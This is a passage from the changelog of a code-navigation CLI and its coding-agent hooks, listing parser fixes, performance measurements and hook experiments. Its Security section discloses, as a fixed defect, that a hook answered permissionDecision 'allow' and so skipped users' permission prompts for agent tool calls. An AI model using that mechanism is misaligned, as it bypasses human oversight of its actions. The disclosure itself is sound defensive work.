+- `--edit-check` counted any `...` in an entry as a variadic tail: a default `const char* s = "..."` (C++) or a callback type `cb func(...int)` (Go) made the list unbounded with a lowered minimum, so `fmt()` and `run( cb )` went unflagged. Only a `...` outside every nested bracket and before the default's `=` counts now. A pack declared inside its own declarator parentheses still counts (`T (&...rs)[2]`, `int (S::*...pm)()`, `int (*...cb)( T )`, CodeRabbit #891), while a function pointer's own C varargs (`void (*cb)( int, ... )`) does not.
+- A `--pack-task` head cut below `total=` kept the cut's `shown=` after the fold printed fewer rows (`shown="31"` over 26 printed rows). It now says the rows it prints, the first 12 and one `<t>` per further file. A head that dropped no row keeps `shown=` equal to `total=`.
+
+Gates: `test/editcheckaritycheck.sh` K9, K10 and K11 (with twins for the comparison stops), `test/packclasscheck.sh` (H) and (I).
+
+### Fixed — format-arity acks written by 0.6.10 and earlier match again
+
+The unchecked-status facet widened the facet bits of a defect-shape site value from two to three, which changed the ack key of every row holding a site whose hash had bit 2 set (about half of all one-site rows; 4 of 8 in a fixture sample): an ack written by 0.6.10 or earlier stopped matching, the row gated again and the ack was listed stale. Such an ack is now re-filed to its current key on read (counted in `acks_rekeyed_by_scheme=`) and written back healed by the next `--quality-ack`. Only rows whose key moved are affected; acks written since are unchanged. New gate `test/defectackschemecheck.sh`, its legacy key recorded from the released 0.6.9 binary.
+
+### Added — `RIPWIRE_DEFS_DECL=typed`: a `--defs` answer in a typed language can carry the declaration and its type (off by default)
+
+With `RIPWIRE_DEFS_DECL=typed`, the first row of a `--defs` answer whose name has one or two definition groups, in C, C++ (CUDA, Metal), Rust, Go, Java or C#, carries `decl=` (its declaration head as written, one line, cut at 120 bytes with `decl_cut=1`) and `type=Name@file:L-E` (the first type the head writes that one in-tree definition binds; a name with several gives `type_defs=N` and no location). `RIPWIRE_DEFS_DECL=1` applies the same rule in every language. `--json` rows and the MCP `find_symbol` symbol carry the same keys, and the legend defines them only when present. Unset or `0` answers byte for byte as before, and `RIPWIRE_DEFS_ENRICH=0` still wins over it. `test/defslookupcheck.sh` (X arms) holds it on C++, CUDA, Metal, Rust, Go, Java, C#, Python and TypeScript fixtures.
+
+### Fixed — one build writes one warm snapshot, however its parse pool was scheduled
+
+Two runs of one build on one tree could write different warm-snapshot bytes. The parse pool merges each worker's rows, and the order in which workers draw files is the work-stealing schedule's. The model build re-sorts most families after the merge, but three it kept as merged: includes, Ruby constant opens, and `--quality-delta` construct hits. Their order, and the snapshot's MODEL section with it, changed from run to run (C1-KEYFIX, #751, saw a permutation of the same rows on 8 of 8 trees). They are now put in fileId order once, after the merge, with a stable sort, so one file's rows keep the order its worker emitted them in. Every other per-file table already had that order. Three model-build sorts whose keys left a field out now key on every field: FFI binding aliases (`lowConf`), route registrations (handler name), and client route calls (line, method).
+
+`RIPWIRE_PARSE_THREADS=<n>` (1 to 256) sets the parse pool's worker count, and the `RIPWIRE_CACHE_STATS` line now reports it as `parse_threads=`. The knob exists for the gate. It does not enter the snapshot's options key, so a one-worker recording and an every-core one name the same file.
+
+Measured on a 3,230-file fixture corpus, ga-libzmq-02 and ga-sinatra-01, and ga-black-01 under `--quality-delta`: a one-worker recording and an every-core recording are now the same bytes, with only the write stamp and its checksum masked. Before the fix, two every-core runs differed. `test/snapdeterminismcheck.sh` holds both cases: one worker against eight, two every-core runs, the whole file, and the decoded families in fileId order with a nonzero row count.
+
+### Changed — flags with no `<dir>` run on the current directory
+
+`ripwire --defs=X` now answers exactly as `ripwire . --defs=X` does, where it used to refuse with "no <dir> given". Bare `ripwire` with no argument still prints the short usage; an explicit `<dir>`, several roots or a git URL behave as before; a home or system directory is still refused as an implicit root; and `--listen` still needs its root on the command line.
+
+### Fixed — `--edit-check` flags a required parameter added in C, C++, Rust and Go, and answers a C/C++ bare name whose header was not updated
+
+After a required parameter was added to a C, Rust or Go function, `--edit-check` answered `incompatible="0"` beside callers that still pass the old count (verb-audit2: 0 of 5 non-TypeScript cells flagged it; TypeScript flagged 36/36). The arity test read ingest's call-comparable arity, which those languages never get, so every definition there accepted any call. A C++ definition that already carried a default or a parameter pack was the same wildcard. `src/editcheckarity.h` now gives every definition in the overload set an accepted RANGE, read off its signature for C, C++, Rust and Go: C `(void)`, a `...` tail and a prototype-less `()`; C++ defaults (on the definition and on a declaration of it) and packs; a Rust `self` receiver (a method call omits it, a path call `T::m( &x, … )` writes it); Go `a, b int` grouping, a `...T` tail and a method expression. A call is flagged only when no overload's range accepts it. A list the reader cannot hold to the indexed parameter count (a macro where the parameters belong, for one) is never guessed: the root says `arity_unknown="N"` and nothing is flagged against it.
+
+`--edit-check=NAME` also refused as "2 distinct contracts" once a `.c`/`.cpp` definition gained a parameter its header declaration did not (5 of 7 bare cells exited 1; 2 of those 5, jq, are this shape, the vscode and zed ones are two real definitions and stay refused). A declaration that would declare the definition but for its parameter list (same name and scope, the definition's file includes it, same C++ scope chain and qualifiers) is now merged into it, and the answer names it: `decl_pair="FILE:LINE" decl_params="N"`, the header's old count — itself the finding, since a caller that sees only the header compiles against the old list.
+
+`test/editcheckaritycheck.sh` holds both, per language: a required parameter added (the stale caller flagged, the base binary flagged none), a compatible add (a C++ default, a C/Go variadic tail, a Rust type change and an unchanged receiver method), the bare name (C/C++ `decl_pair=`; Rust/Go answer, and two real definitions in two files stay refused), an unread macro-built list, and C++ overloads (flagged only when no overload fits).
+
+### Changed — the first `--edit-check` after a commit no longer re-parses the whole HEAD tree, and the `--dry-run` preview parses the edited file once
+
+`--edit-check` (plain, or as the `--edit-payload FILE --dry-run` preview) and `--quality-delta` compare the working tree with a baseline built from git HEAD. That baseline's parse cache was named by the HEAD commit, so the first such run after any commit found no cache and re-parsed every committed file. On this repo (4,996 files), a one-file commit gave `cache-stats reparsed=4991 reused=5`. Each cache record is checked file by file when it is loaded (parser version, content hash, and the file's ctime, which an extraction cannot forge). So a record from the previous commit is exactly right for every file the new commit did not change. The baseline now starts from the newest cache of the same repository and `--exclude` set, and re-parses only what the commit changed: `reparsed=3 reused=4993` after a 3-file commit. The older cache is copied, not moved, so it stays valid for its own commit. With no older cache (a first run, or a fresh cache directory) nothing changes.
+
+The preview also used to parse the edited file twice: once with the payload spliced in, and once as it is on disk, only to count its parse errors before the edit. The run's own index already holds that count, so the preview now reads it from there. It still parses the on-disk file when the index cannot vouch for the count: never measured, or measured on bytes of a different length. With `RIPWIRE_STATS` set, the preview prints `[stats] edit-preview parses=N error_baseline=index|parse`.
+
+Answers are unchanged. `test/editpreviewwarmcheck.sh` holds the warm preview byte-identical to a fully cold one, and to the post-apply `--edit-check`, on three fixtures: a contract change, no change, and a new caller break. It also holds that identity on the first run after a commit.
+
+Measured on a Release build, medians, on a machine under a load average of about 40 on 18 cores (not a quiet machine, so read these as wall clock under contention):
+
+- **First preview after a one-file commit, this repo (n=5):** 11.63 s to 8.20 s wall, 22.73 s to 14.09 s CPU. An agent hook measured the first plain `--edit-check` after a new HEAD at 10.11 s with a warm cache. Its 15.36 s preview was a cold-cache run, which this change does not speed up (below).
+- **Warm preview, this repo, target `src/graph.h` (1.2 MB) (n=10):** 0.945 s to 0.78 s wall, 1.335 s to 0.995 s CPU, against 0.32–0.37 s for a plain `--edit-check`. The second parse of `src/graph.h` was about 0.33 s CPU. The rest of what the preview adds is about 0.22 s, mostly the call graph rebuilt over the edited tree.
+- **Warm preview, envoy (`source/common/http/utility.cc`, n=5):** 9.19 s to 7.14 s wall, which is within this machine's noise, and 2.85 s to 2.77 s CPU, against 2.12–2.49 s for a plain run. A 65 KB file's second parse is small. Rebuilding the call graph over the edited tree is the preview's cost here.
+- **Warm preview, llvm (`llvm/include/llvm/ADT/StringExtras.h`, n=5):** 33.31 s and 37.56 s wall, 38.25 s and 38.08 s CPU: no change. A plain run takes 4.62–5.24 s. Nearly all of the preview is the call-graph rebuild over the edited tree (4.36 GB peak). Reusing the warm graph is not part of this change.
+- **Cold preview (a fresh cache directory):** no change outside noise. This repo (n=3): 11.92 s and 10.12 s wall. Envoy (n=3): 21.47 s and 25.03 s. llvm (n=1): 287.30 s and 339.08 s.
+
+### Changed — `--edit-check` reads the `at=` stamp once per answer
+
+`--edit-check` builds two documents in one call: the verdict-only candidate and the full document. Both carry `at=`, and each read the stamp (`git rev-parse HEAD`, `git status --porcelain`, the shallow probe) for itself. So every answer whose candidate was taken, clean tree or dirty, started a second `git status --porcelain` and two more `rev-parse` children for a value the process already held. The full document now carries the candidate's read, so the stamp's three children run once. Nothing writes to the work tree between the two reads, so the output is byte-identical. The `--dry-run` preview never takes the candidate and already read the stamp once; it is unchanged.
+
+The STAMP record that serves a one-shot `--for` (`ripwire-qstamp-*`, #752) cannot answer the dirty bit and is not used here. The record keys only files in the git directory and the environment. An unstaged edit or a new untracked file changes none of those, so a stored `+dirty` bit would be served stale.
+
+Gate: `test/editcheckstampcheck.sh` counts git children through a PATH shim, for a clean tree, a dirty tree, and a control where the candidate is not taken.
+
+### Added — an `--impact` answer says what it provably covers (`stop=`, `covered_d=`)
+
+A blast-radius answer reaches hundreds of symbols and its window is cut, so it is never "exact"; what it can prove is a band. The file
+rollup lists files nearest first, so when the first file it leaves out is K+1 hops from the symbol, every file within K hops is a
+row: `<files covered_d="K">` says so, and the root carries it in words — `stop="covered to d=K: every file within d=K of SYM in the
+indexed call graph is listed (F of N files); files_next= lists the deeper ones."`. An uncut answer lists every reaching function:
+`stop="covered: every function that reaches SYM in the indexed call graph is listed, with its file. Read a listed file for a body;
+nothing further to search."`; a cut answer whose rollup is whole (`files_capped="0"`, a raised `--limit`) lists every reaching file:
+`stop="covered: every file with a function that reaches SYM in the indexed call graph is listed (N files). Read a listed file for a
+body; nothing further to search."`. A `--for` question routed to `--impact` gets the same page. Never when a caller may be missing from the
+reach (declined calls, value uses, interface contracts, slot or pattern dispatch, unproven definitions, a hedged ring), on a file
+selector (its importers are one hop of imports), when the cut falls inside the first hop, nor with `--legend=full` or `--json`.
+`--exploratory-stop=off` (or `RIPWIRE_EXPLORATORY_STOP=0`) serves every answer as before.
+
+### Changed — the first-edit check gets its own randomized arm, independent of the primer (2x2)
+
+On the owner's ruling, the before-the-first-edit check (`hooks/ripwire-nudge.sh` §FIRSTEDIT) now has its own assignment. That gives four cells: neither, primer only, check only, both.
+
+- **Assignment.** While the meter is counting, an unforced session is hashed on or off by 32-bit FNV-1a of `ripwire-first-edit/v1:` + the session id. It is a different hash family from the primer's `cksum`, because a salted CRC would be correlated with the primer. With counting off, the check is off, as in the previous release.
+- **Primer unchanged.** The primer assignment is the same function as before, so every session id keeps its historical primer arm.
+- **Forcing.** `first_edit=1|0` in `meter.conf`, or `RIPWIRE_FIRST_EDIT=1|0`, force the check and override the hash. Forced sessions are logged as `forced-on` or `forced-off`.
+- **The primer no longer gates the check.** A primer-control session whose check arm is on gets the check.
+- **Schema v4.** Every meter row now carries `primer` (the same value as `arm`) and `first_edit` (`on|off|forced-on|forced-off`).
+- **Readout.** `bench/substitution_report.py` prints the 2x2 table, with sessions per cell, forced and mixed-label sessions set apart, and a rate per cell. The primer-only comparison is still the `by arm` block, pooled over the check arm.
+- **New seam.** `ripwire-nudge.sh --arm-cells` prints the assignment for a list of session ids.
+
+Over 1,000 fixed ids the cells are 233 / 257 / 255 / 255. Gate: `test/hookcheck.sh` section (17), FX1–FX8, plus FE5/FE6 rewritten for the independent arm.
+
+### Added — an opt-in check of the symbol before the first edit of a session
+
+With `first_edit=1` in `~/.ripwire/meter.conf` (or `RIPWIRE_FIRST_EDIT=1`), `hooks/ripwire-nudge.sh` adds context the first time a session edits an existing source file (Edit, Write or MultiEdit). The context is a short `--edit-check` of the definition the edit touches. It gives the contract status, the callers (any call site that provably no longer fits is flagged), and the tests that reach the symbol (`--affected`). When an Edit's `old_string` sits inside one definition, the status is a preview of the pending bytes (`--edit-payload --dry-run`), so an edit that adds a parameter reads `status=contract-change` before anything is written. A Write, a MultiEdit, or a preview the binary refuses gets the check of the current tree, and the text says which one it is.
+
+- It is off by default. An unconfigured install behaves exactly as before, so the live primer A/B is unchanged.
+- It runs once per session. A non-source file, a missing file and a new file do not use up the check.
+- It has a hard deadline: 2000 ms by default, set by `RIPWIRE_FIRST_EDIT_MS`. The check runs in its own process group. One watchdog (a single `sleep`, then one kill of that group) stops it at the deadline. The edit is never held up.
+- The plain check comes first. The current-tree check and the tests are finished and saved before the preview starts, because the preview can take much longer on a large file (15.36 s on `src/graph.h`). If the deadline falls inside the preview, the agent still gets the plain check, with a "preview did not finish" note (`nudge=first-edit-plain`). Only a deadline that falls before the plain check finishes gives the one `skipped: timeout` line.
+- Its output is at most 1536 B: two definitions, five callers each and three tests. A cut is disclosed.
+- It never returns a permission decision. The `(15)` sweep now includes an Edit payload with the check opted in, and PD5 requires the hook to speak on it.
+- When it is on, it follows the meter arms. The treatment arm speaks. The control arm stays silent and logs the same moment as `nudge=first-edit-control`. Delivered rows read `first-edit` or `first-edit-plain` (both `nudged=1`), `first-edit-timeout` or `first-edit-nosym`.
+- The Codex wrapper (`ripwire-codex-nudge.sh`) carries the same text.
+- It sees only structured edits. A first change made through the shell (`sed -i`, a redirect) gets no check.
+
+The idea comes from Patel et al., *PAUSE* (arXiv 2610.29870), and Varun, *Before the First Edit?* (arXiv 2610.35992). Gate: `test/hookcheck.sh` section (16), arms FE1–FE9.
+
+### Fixed — `--for` defines a module-scope owner that only its `<tail>` names
+
+The legend clause for a file's module scope (`<file-scope>`, `t="modscope"`) was decided from the `<d>`/`<hops>` row head alone, before the header. An owner that ranked past that head still reached the answer as a `<tail>` pointer row (`sym="…,<file-scope>"`) and was printed with no definition. The clause now also rides when a printed tail row names an owner; an answer with no owner row is unchanged. Reported by the M5 session (affectedcheck (8f) on #790's tree, `--for --legend=full 'emit xml attributes'`). On a paged answer the clause travels with the page that prints the owner (forpagelegend.h, a value trigger on the escaped `&lt;file-scope&gt;`), so a page 1 with no owner row sends no clause in advance; before this, #790's page 2 printed the owner with no definition on page 1 or page 2. `test/affectedcheck.sh` (8g) holds both on a fixture whose only owner ranks into the tail.
+
+### Fixed — `test/fuzz/run.sh` sweeps every registered grammar fuzzer, read from CMake for #765 (#771, thanks @Aadithya-kl)
+
+The sweep's grammar list was typed into `run.sh` and had fallen behind: it ran 17 of the 25 `ripwire_fuzz_<name>` targets that `CMakeLists.txt` builds, so `toml`, `yaml`, `csharp`, `c`, `php`, `lua`, `gdscript` and `proto` were built and never fuzzed. `run.sh` now reads the NAME of every `add_ripwire_fuzzer( NAME LANGUAGE KEY )` line, so a new grammar is swept once it is registered; `run.sh --list` prints that list, and a third argument or `RIPWIRE_FUZZ_GRAMMARS="lua proto"` narrows a run (a name with no such line is refused, exit 2). `proto` gains the seed (`test/fuzz/seeds/proto/valid`) the other 24 already had. `test/g1configcheck.sh` now compares `run.sh --list` with the CMake lines, checks the override, checks a seed for every registered grammar, and takes its configured-model expectation from the same lines (it still said 24). Against the old `run.sh` the new arm fails naming exactly those eight grammars. What it does not mean: nothing here says the eight newly swept grammars are crash-free; this change was not run under a libFuzzer build.
+
+### Fixed — the two `git diff` reads keep their own deadline, so unbounding the history walk no longer unbounds them
+
+`RIPWIRE_GIT_WALK_SECONDS=0` means "no limit" on the history walk, and that is a reasonable thing to ask for: `scripts/ci-xplat-outputs.sh` exports exactly that so the walk **completes** and two runs of one script on one runner have nothing to differ about. The same variable also governed the deadline on `git diff --name-only` and `git diff --numstat` in `src/prcontext.h`, which are not the walk. So that export silently left those two reads with no deadline at all: a git that hangs or crawls in a diff would hold ripwire inside its pipe read until the caller's own timeout killed it, on `--pr-context`, `--affected`, `--map-diff`, `--situ` and the MCP `situational_awareness`/`affected` verbs.
+
+The two reads now keep their own clock: `kGitReadMaxSeconds`, moved by `RIPWIRE_GIT_READ_SECONDS`, with `0` meaning "no limit" there too (opt-in, and read by nothing else). A cut read is unchanged in what it serves — the list is refused, or falls back to the tree-level one, never served as the prefix it reached.
+
+**Its default is 20 s, which is the number the walk's budget starts from, so this changes nothing for a caller that does not set `RIPWIRE_GIT_WALK_SECONDS`.** It does change one thing for a caller that did: that variable no longer moves the diff reads in either direction, so a script lifting the walk budget to give a slow diff more room has to lift `RIPWIRE_GIT_READ_SECONDS` as well. Two gates in this repository were doing precisely that and are updated.
+
+This was a **latent** hazard, not a live defect: `ci-xplat-outputs.sh` scopes its export to its own process, and its whole ripwire surface (`--callers`, `--expand`, `--for`, `--impact`, `--version`, and one MCP session doing `initialize`/`tools/list`/`impact`) never reaches either reader. The exposure was anyone exporting the walk budget process-wide — in a CI environment, or in a shell before running `--situ`.
+
+Raised by CodeRabbit on #907. `test/gitreaddeadlinecheck.sh` holds it, driven by a `git` shim that sleeps past the deadline rather than by a timing threshold on our own code: with the walk budget at `0`, a git sleeping 90 s in `--numstat` is cut at 20 s and the files are served from the tree-level list; both reads keep one budget each; the read budget decides the reads while a *different* walk budget is set; `0` is honoured; a malformed value keeps the default rather than becoming "no limit"; and a source arm pins each deadline to its own reader so a future edit cannot re-couple them silently. On the pre-fix binary the first of those runs outlives its own timeout, which is the gate's positive control.
+
+### Changed — one-shot verbs start fewer git processes
+
+A one-shot CLI run over one root now asks each git fact once: one `git rev-parse` answers whether the clone is shallow, the prefix and HEAD, and a repeated HEAD check is not re-run. `--for` starts 11 git processes cold instead of 15 on this repository, and `--merge-scout` 16 instead of 20. Output and exit codes are unchanged. `RIPWIRE_NO_GIT_MEMO=1` turns it off; `RIPWIRE_STATS=1` prints `ripwire: stats <verb> git_spawns=N` on stderr. Measurements: `docs/EVALS.md`. Gate: `test/gitspawncheck.sh`.
+
+### Added — `--callers`, `--defs` and `--grep` say whether they hold the whole set (`set=`), and definitions carry their signature (`sig=`)
+
+The `set=` grade that `--for` puts on its callers and definitions blocks now also rides on the verbs. A `--callers` answer's root says `set="exact"` (one definition, and every site of its name in the indexed tree proven) or `set="floor" why="K:N" unproven=` (at least these, with N sites of kind K unproven). Each `--defs` name says `set="exact"` (every parsed definition the name binds is a row) or `set="floor"` with `why=cut` (a window of `defs=`) or `why=defs:K`. A `--grep` root restates `complete=` as `set=`: `set="exact"` when `complete="1"`, else `set="floor"` with `why=` naming what withheld it (`regex`, `short`, `cut`, `tier:N`). The same verbs routed from `--for`, and the where-defined tiny page, carry the grade too. A `--for` question that reads as "who calls X" and binds one function gets `class="who-calls" answer="callers" grade=` on its root. JSON, columnar and MCP answers carry no grade yet. `--answer-grade=off` (or `RIPWIRE_ANSWER_GRADE=0`) turns all of it off, byte-identical to before.
+
+A `--defs` row now carries `sig=`, the definition's signature up to its body, whitespace folded, cut past 90 bytes with an ellipsis. A where-defined `--for` question's tiny page adds ` | SIG` after the named definition's line. `--def-sigs=off` (or `RIPWIRE_DEF_SIGS=0`) turns it off, byte-identical to before; the flag decides over the variable both ways. Covered by gates `test/answergradecheck.sh` and `test/defsigcheck.sh`.
+
+### Changed — `--grep` leaves out the plain `<enc>` rows
+
+`--grep` no longer prints an `<enc>` row that only repeats a name every hit's `in=` already carries, with its `callers=`/`defs=`/`cx=` (and the `callers_floor=`/`floor_next=` that qualify that count). The root names the rows it left out as `enc_cut=N`, defined in the answer's own legend, and the clauses that defined the dropped attributes leave the legend with them. Rows that say more stay: `--handles` (`h=`/`handle_omitted=`), a metrics lens (`amp=`/`tested=`) and an L4 carrier (`reads=`/`vals=`). Fewer than three plain rows beside a kept row are not cut, since `enc_cut=` and its clause would cost more than they save. The cut is a payload cut in both legend dialects, so the compact answer stays a legend-only change of the full one (the full prose defines `enc_cut=` when it rides). The grep render the `--for` route evidence reads keeps every row. `RIPWIRE_GREP_SLIM=0` restores the previous bytes. The MCP `grep` verb is unchanged.
+
+Measured against main 03cbe7115 on 17 cells: the brief-shape-audit grep questions on jq, vscode, zed and cockroach (10; llvm left out, it runs on the M5) and the seven fire321 `--grep` calls (hono, textual, tmux). The median answer went from 4,524 B to 3,914 B, and the total from 100,353 B to 83,291 B (17 %). Every hit site was identical in all 17 cells, and the PREREG items stayed at 76 of 76. With `RIPWIRE_GREP_SLIM=0` the output was byte-identical to the base on all 17. `test/grepslimcheck.sh` holds the change. Its arms: the OFF answer carries plain rows and the ON answer carries none, with `enc_cut=` equal to that count (it fails if no case has rows to cut); OFF less those rows equals ON; ON is smaller; the legend swap; the tight-size rule; the full-legend payload equals the compact payload; `--handles` is identical ON and OFF. `docs/EVALS.md` §5 fact 1 is rewritten: the twelve uncapped small-hit queries of `test/grepbytescheck.sh` moved from a +61.5% payload increase over plain grep to parity (a 4.0% median cut on the dev machine, 4 of 12 larger), and that arm now holds a ±40-point parity band instead of a sign.
+
+### Fixed — a C# generic member call keeps its receiver; a C/C++ macro body's `name<T>(` is a call
+
+In C#, the called name of `Util.Make<int>( x )` or `w.Bump<int>()` sits inside a `generic_name`, and the receiver reader took that wrapper for the member access. Every generic member call was read as having no receiver, so `--callees` listed the right method and every namesake in another class, all `via="name"`. The receiver is now read through the wrapper, for `?.` calls too, and only the receiver's class is listed. A bare generic call (`Make<int>( x )`) still has no receiver.
+
+In a function-like `#define` body, a call written with explicit template arguments was not read as a call. envoy's `THROW_OR_RETURN_VALUE` expands to `::Envoy::returnOrThrow<type>( expression )`, so `--callers=returnOrThrow` listed 3 direct callers and none of the macro's 171. It now lists the macro and the callers through it (20 rows shown, 153 more behind `via_macro_next`), and envoy's map gains 26 edges. The template argument list must be written flush against the name, and nested `<>`, `<`/`>` inside parentheses, string literals and line continuations are read through. A comparison such as `a < b > ( c )`, `x<y && z>( w )` or `x<y && -z>( w )` is not read as a call, and a `.c` file's macros are not changed, since C has no templates. A list still open after 1 KB is not read as a call, and `--skipped` lists its file as `extract-partial`.
+
+`test/genericskipcheck.sh` holds both fixes: 16 positive arms that fail before the change, the same calls without type arguments as controls, 9 comparisons that must not read as calls, and the 1 KB bound (a list under it is a call, a list past it is disclosed).
+
+### Changed — churn and co-change leave bot commits out, and an exact file move is no longer churn
+
+The history walks behind `--hotspots`, `--rank-by=churn` / `churn-decay`, `--cochange`, `--situ` and `--quality-delta`'s short-horizon churn now read whose commit it is. A commit by a bot author (a name or email ending in `[bot]`, or one of a few listed automation accounts such as Dependabot's, Renovate's and GitHub Actions') touches nothing, so a lockfile a bot rewrote fifty times no longer tops the hotspots or the co-change pairs; the answer ends with `bots_skipped=N`, and the new `--include-bots` keeps them (`bots_included=N`). A commit whose `Co-Authored-By:` trailer names a coding agent is kept and counted (`agent_commits=N`). The walk now reads each change's blob ids (`--raw --no-abbrev`, still no blob read, so a blobless clone walks as before) and pairs a delete and an add of the same blob in one commit as an exact move: a pure `git mv` is no churn event and no co-change, and the moved file's older history follows it to its new path (`renames=N`). A block of lines moved inside or between files is one edit of each file it touches, as before. The three counts ride one comment after the answer, the same way `history_cut` does, and only when one is non-zero. `--owners` is unchanged. The qchurn cache keys on the bot policy and moves to scheme 6. A side effect: the `__C__` merge-path collision that `test/gitframingcheck.sh` used to pin as disclosed is now closed. Measured against the pre-change binary, `--hotspots` top 20: this repository keeps the same 20 files (2 change place, 7 lose a little churn; 23 bot commits and 34 exact moves); kubernetes swaps 3 of 20 and 6 of the rest change place (682 bot commits, mostly merge commits by `kubernetes-prow[bot]` that `-c` lists whenever both sides touched a file, and 345 exact moves). Asking git for exact renames instead (`-M100%`) was measured and refused: it turns off the combined diff's fast path, 0.64 s → 6.13 s of git on kubernetes' 12-month window; the walk as shipped costs what it cost before (0.47–0.52 s). Research audit 2026-11-26 items 1 and 8 (MSR'26 arXiv:2602.13170; arXiv:2611.10530). New gate `test/historyhonestycheck.sh`.
+
+### Changed — the Claude Code SessionStart primer no longer repeats a block already in CLAUDE.md
+
+With both the CLAUDE.md block from `ripwire wrap claude` and the `--hook` install in place, Claude Code received the same
+3,869 B of guidance twice, re-read on every request (about 1,640 tokens; measured offline by running the hook against a
+throwaway install). The primer now stays silent when a CLAUDE.md that Claude Code loads at session start (user level,
+managed policy, or CLAUDE.md, .claude/CLAUDE.md or CLAUDE.local.md in the working directory and its parents) holds the
+block word for word. The match is exact; line endings are ignored, and HTML comments are removed first, as Claude Code
+removes them. A block that is absent, older or edited still gets the current one, unchanged from before. So does a block
+behind an `@import`, which is not followed, and any session whose user, managed or project settings name `claudeMdExcludes`
+or set an instruction mode (`instructionFiles`) other than the default, since `managed-only` skips the project, local and
+user CLAUDE.md files. A CLAUDE.md over 4 MiB, which Claude Code skips, does not count either.
+Codex's primer is unchanged. `ripwire wrap claude` now says pasting the block is the reliable path, since the hook sends
+it only in sessions where the primer is on (not the control arm). `test/hookcheck.sh` (3i6) holds each case.
+
+### Security — the opt-in tool-call router hook no longer approves the call it comments on
+
+`hooks/ripwire-claude-toolroute.sh` is the opt-in Claude Code PreToolUse arm that suggests a ripwire command when the agent reaches for a recursive grep or a source-file Read. When it spoke, it answered `permissionDecision:"allow"` beside its `additionalContext`. In Claude Code, `"allow"` skips the user's permission prompt. So in a session with this hook installed, any Bash or Read call it chose to comment on ran without the prompt the user had configured. That included a compound Bash command whose first segment was a recursive grep (`grep -rn X src/ && <anything>`). The hook now returns `additionalContext` only, and the user's own permission flow decides, as with the other ripwire hooks. The suggestion text is unchanged.
+
+No other hook returned a decision on its default path. One more could, but only when set by hand: `ripwire-nudge.sh --agent-brief` added `permissionDecision:"allow"` when `RIPWIRE_AGENT_BRIEF_DECISION=allow` was exported. That was a probe knob no installer registered. It is **removed**: the variable is no longer read, and the mode never returns a decision. No hook returns `deny` or exits 2.
+
+Gate: `test/hookcheck.sh` section (15). It runs every hook under `hooks/` with no argument and with each mode the hook accepts, under the meter arms treatment, control and unset, on 13 payloads (the compound Bash case included). An extra arm runs every `--agent-brief` mode with `RIPWIRE_AGENT_BRIEF_DECISION=allow` exported, which proves the knob is gone, not just unset. That is 650 runs. It fails if any output carries `permissionDecision` or a top-level `decision`, or if any run exits 2. On the base, the tool-call router failed 8 runs, and the knob arm failed 4 more (`ripwire-nudge.sh` and `ripwire-codex-nudge.sh`, on the Agent and Task payloads). Arm PD2 requires the router to actually answer on the grep and compound payloads, and PD4 requires `--agent-brief` to answer under the knob arm, so neither check can pass on silence. Four hooks printed nothing on these payloads, so PD1 says nothing about them: the two prompt routers and the two legend-seen hooks. Their own gates (`test/routehookcheck.sh`, `test/legendseenhookcheck.sh`) already assert that they return no decision.
+
+### Changed — a `--for --legend=full` answer no longer spills past an agent's inline limit; a file path or a receiver spelling is answered in the call that missed
+
+**Spill (3a).** An agent harness shows about 30,000 characters of a tool's output inline and only a 2,000-character preview past that. `--for … --legend=full` kept the whole legend on one unpaged page, so 13 of 15 measured answers (hono, textual, tmux, ripwire's own tree) were 25,814–48,644 B and reached the agent as a preview. When stdout is not a terminal, page 1 at the default page size is now held to 28,000 B (`RIPWIRE_INLINE_CAP_BYTES`, `0` = off): a `--legend=full` answer within it is served exactly as before; one past it is served answer-first in pages, and its `next=` spells `--legend=full --page-bytes=12000:2`. `--legend=full --page-bytes=N` is now accepted (the answer-first paged form; `--legend=first` with `--page-bytes` is still refused). An explicit `--page-bytes` of another size, a terminal, and `--page-bytes=0` are untouched.
+
+**Not found (3b).** `--callers=src/utils/url.ts` (a file where a symbol is expected) now answers with the callers of that file's definitions that another file calls (`file=` on the root); `--defs=PATH` lists that file's definitions spelled `FILE:NAME`. A Go receiver spelling (`(*Context).Plan`, `pkg.(*T).m`, a trailing `()`) is read as `Context.Plan` with a one-line stderr note. Only a selector that binds nothing as typed is recovered, and an unknown qualifier is still refused. The MCP `find_referencing_symbols` / `find_symbol` tools share the same binder. `RIPWIRE_NOTFOUND_RECOVER=0` restores the not-found page byte for byte.
+
+### Documented — `docs/LINEAGE.md` refreshed against the 2026-11-26 research audits: six rows added, twelve corrected or qualified, three tools surveyed
+
+Six §2 rows were added, and each one points at code that ships today. Chidamber & Kemerer back `cbo=` on `--metrics`. MacCormack, Rusnak & Baldwin back `propagation_cost=` on `--arch`. Both are citation debt: the code cited them before the table did. Xu & Wu on MCP error text back the refusal retry clause and `next=`. CuraLoc backs `--pack-task` and the MCP `batch` verb. Two vendor sources are labelled as not peer-reviewed: the Claude Code output-limit documentation behind `kOutputCeilingChars`, and Anthropic's tool-writing post behind `next=` and the refusal table. Twelve existing rows now carry follow-ons that weaken, correct or strengthen them:
+
+- Louvain can return disconnected communities (Traag et al. 2019). Nothing here checks for that yet.
+- The metric-feedback row had read two Pass@1 improvements as two Pass@1 levels. It now says what the abstract says, with two replications and a gaming caveat.
+- The agent-maintainability row is narrowed to "in that study". A second study is cited where complexity does track model comprehension failure.
+- The AI-smells row's law is scoped to generated code. A 50-project open-source study finds lower smell density in the agentic era.
+- Seventy-four percent of hotspot edits come from bots (MSR 2026), and nothing here filters them yet.
+- The Cognitive Complexity, Posnett, Gall, Shotgun Surgery, Lanza & Marinescu, keyword-search and Marmoset rows have dated follow-ons. One of them, the keyword-search follow-on, is a pre-registered study that cuts against the no-embeddings choice for small models.
+
+Three §3b tools were added: ColGREP, CodeAssure and the SWE-rebench trajectory-analyzer. The counts are now 49 repositories, 85 papers and 240 surveyed tools. `test/readmedriftcheck.sh` arm (H2) now reads arXiv ids from a row's Work cell only, so a follow-on cited inside a row is not counted as a folded paper. It also refuses a publication date later than the README's as-of date, which it used to count as recent. New controls (H2b) and (H2c) prove both. The README recency sentence re-derives as nineteen 2026 papers, two in the last two months and none in the last thirty days, as of 2026-11-26.
+
+### Changed — the literal scan finds a pattern 2-9x faster (`--grep` and the `--for` literal blocks)
+
+A literal scan used `std::string::find`, which stops at every copy of the pattern's first byte. It now calls
+`rw::strkern::find( hay, needle, from )` (`src/infra/strkern.h`), a first-and-last-byte filter with NEON, AVX2 and a portable
+scalar twin side by side, which returns exactly what `std::string_view::find` returns for every input. The hits, their order and
